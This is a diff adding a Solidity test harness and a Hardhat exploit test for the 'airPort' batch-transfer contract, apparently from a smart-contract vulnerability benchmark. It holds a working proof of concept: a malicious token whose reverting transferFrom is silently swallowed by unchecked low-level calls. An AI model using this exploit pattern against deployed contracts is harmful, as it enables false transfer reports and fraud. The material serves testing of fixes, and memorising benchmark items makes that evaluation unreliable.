@@ -1,0 +1,123 @@
+```solidity
+pragma solidity ^0.4.24;
+
+import "../dataset/unchecked_low_level_calls/0x4b71ad9c1a84b9b643aa54fdd66e2dec96e8b152.sol";
+
+// A well-behaved ERC20-like token used for the honest functional check.
+contract GoodToken {
+    mapping(address => uint) public balanceOf;
+    mapping(address => mapping(address => uint)) public allowance;
+
+    function mint(address to, uint v) public {
+        balanceOf[to] += v;
+    }
+
+    function approve(address spender, uint v) public returns (bool) {
+        allowance[msg.sender][spender] = v;
+        return true;
+    }
+
+    // selector == keccak256("transferFrom(address,address,uint256)")
+    function transferFrom(address from, address to, uint v) public returns (bool) {
+        require(balanceOf[from] >= v);
+        require(allowance[from][msg.sender] >= v);
+        balanceOf[from] -= v;
+        balanceOf[to] += v;
+        allowance[from][msg.sender] -= v;
+        return true;
+    }
+}
+
+// Malicious "token": its transferFrom always fails (reverts). Because airPort
+// ignores the return value of the low level call, airPort.transfer still
+// reports success even though no tokens ever move. A correct fix that checks
+// the call result will instead revert.
+contract Attacker {
+    uint public attempts;
+
+    function transferFrom(address /*from*/, address /*to*/, uint /*v*/) public returns (bool) {
+        attempts++;
+        revert();
+    }
+}
+```
+
+```javascript
+const fs = require("fs");
+const path = require("path");
+const { expect } = require("chai");
+const { ethers } = require("hardhat");
+
+const ARTIFACT = path.join(
+  __dirname,
+  "../../artifacts/contracts/dataset/unchecked_low_level_calls/0x4b71ad9c1a84b9b643aa54fdd66e2dec96e8b152.sol/airPort.json"
+);
+
+describe("airPort unchecked_low_level_calls", function () {
+  let airPort, airPortAddr;
+  let signers, user, recipient;
+
+  const V = 1000n;
+
+  beforeEach(async function () {
+    signers = await ethers.getSigners();
+    user = signers[0];
+    recipient = signers[1];
+
+    const json = JSON.parse(fs.readFileSync(ARTIFACT));
+    const F = await ethers.getContractFactory(json.abi, json.bytecode);
+    airPort = await F.deploy();
+    await airPort.waitForDeployment();
+    airPortAddr = await airPort.getAddress();
+  });
+
+  it("functional check", async function () {
+    // Honest usage: a real token, user approves airPort, batch transfer moves tokens.
+    const GoodF = await ethers.getContractFactory(
+      "contracts/llm/0x4b71ad9c1a84b9b643aa54fdd66e2dec96e8b152_attack.sol:GoodToken"
+    );
+    const token = await GoodF.deploy();
+    await token.waitForDeployment();
+    const tokenAddr = await token.getAddress();
+
+    await (await token.mint(user.address, V)).wait();
+    // airPort is msg.sender inside transferFrom, so it must be approved.
+    await (await token.connect(user).approve(airPortAddr, V)).wait();
+
+    await expect(
+      airPort.connect(user).transfer(user.address, tokenAddr, [recipient.address], V)
+    ).to.not.be.reverted;
+
+    expect(await token.balanceOf(recipient.address)).to.equal(V);
+    expect(await token.balanceOf(user.address)).to.equal(0n);
+  });
+
+  it("exploit", async function () {
+    // Malicious token whose transferFrom reverts. On the vulnerable contract the
+    // failed low level call is ignored, so airPort.transfer still returns true
+    // and does not revert. A fixed contract (checking the call result) reverts.
+    const AttackerF = await ethers.getContractFactory(
+      "contracts/llm/0x4b71ad9c1a84b9b643aa54fdd66e2dec96e8b152_attack.sol:Attacker"
+    );
+    const attacker = await AttackerF.deploy();
+    await attacker.waitForDeployment();
+    const attackerAddr = await attacker.getAddress();
+
+    // On the vulnerable contract this returns true despite the token failing.
+    const ok = await airPort
+      .connect(user)
+      .transfer.staticCall(user.address, attackerAddr, [recipient.address], V);
+    expect(ok).to.equal(true);
+
+    // And the state-changing call does not revert even though nothing transferred.
+    const tx = await airPort
+      .connect(user)
+      .transfer(user.address, attackerAddr, [recipient.address], V);
+    const rc = await tx.wait();
+    expect(rc.status).to.equal(1);
+
+    // The malicious token was actually invoked (its revert was swallowed).
+    expect(await attacker.attempts()).to.be.greaterThan(0n);
+  });
+});
+```
